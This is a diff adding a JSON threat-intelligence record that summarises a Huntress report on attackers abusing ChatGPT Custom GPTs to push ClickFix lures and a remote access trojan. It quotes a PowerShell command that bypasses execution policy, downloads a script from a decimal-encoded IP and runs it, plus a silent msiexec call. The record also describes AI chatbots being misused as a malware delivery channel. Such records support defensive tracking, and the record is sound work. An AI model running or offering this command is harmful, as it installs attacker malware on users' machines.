@@ -1,0 +1,27 @@
+{
+ "id": "2026-09-28-huntress-attackers-abuse-chatgpt-custom-gpts-to-deliver-rat-via-clickfix",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Attackers Abuse ChatGPT Custom GPTs to Deliver RAT via ClickFix",
+ "url": "https://www.huntress.com/blog/chatgpt-custom-gpts-clickfix-rat",
+ "published": "2026-09-28",
+ "summary": "Huntress researchers reveal how attackers are exploiting ChatGPT Custom GPTs to spread ClickFix lures and DLL-sideloaded malware. See the full breakdown.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "\\\"C:\\\\WINDOWS\\\\system32\\\\WindowsPowerShell\\\\v1.0\\\\PowerShell.exe\\\" -ExecutionPolicy Bypass \\\"irm 1614733393/12 | Out-File $env:temp\\\\1777.ps1;& $env:temp\\\\1777.ps1\\\"",
+   "section": "The Custom GPT lure"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "msiexec /qn /norestart",
+   "program": "msiexec.exe",
+   "section": "Stage 1: Numbers all the way down"
+  }
+ ]
+}
